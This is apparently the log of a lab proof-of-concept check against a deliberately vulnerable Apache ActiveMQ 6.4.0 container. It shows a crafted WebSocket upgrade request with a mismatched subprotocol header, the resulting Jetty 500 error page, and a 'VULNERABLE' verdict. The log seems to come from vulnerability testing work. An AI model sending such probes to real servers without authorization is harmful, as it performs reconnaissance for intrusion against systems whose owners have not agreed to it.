@@ -1,0 +1,33 @@
+command: lab/activemq-149118/poc.py --arm vuln --mode check
+target: 10.20.0.226:8196 (docker.io/apache/activemq:6.4.0, ff-activemq-149118-vuln)
+probe: GET / with Upgrade: websocket and Sec-WebSocket-Protocol: x-check-473ce886
+
+request as sent:
+GET / HTTP/1.1
+Host: 10.20.0.226:8196
+Upgrade: websocket
+Connection: Upgrade
+Sec-WebSocket-Version: 13
+Sec-WebSocket-Key: Aj+SvMF5PJJ+FW5+C8UePA==
+Sec-WebSocket-Protocol: x-check-473ce886
+
+response status line: HTTP/1.1 500 Server Error
+response body: 706 bytes, sha256 40c1ebb4cbceb8fb24b02e9cd70ff6c31c71862a6f9a149f931db4fafd6b1b09
+  <html>
+  <head>
+  <meta http-equiv="Content-Type" content="text/html;charset=ISO-8859-1"/>
+  <title>Error 500 org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</title>
+  </head>
+  <body>
+  <h2>HTTP ERROR 500 org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</h2>
+  <table>
+  <tr><th>URI:</th><td>http://10.20.0.226:8196/</td></tr>
+  <tr><th>STATUS:</th><td>500</td></tr>
+  <tr><th>MESSAGE:</th><td>org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a protocol not present in offered protocols</td></tr>
+  </table>
+  
+  </body>
+  </html>
+
+expected on vuln: 500   observed: 500
+verdict: VULNERABLE
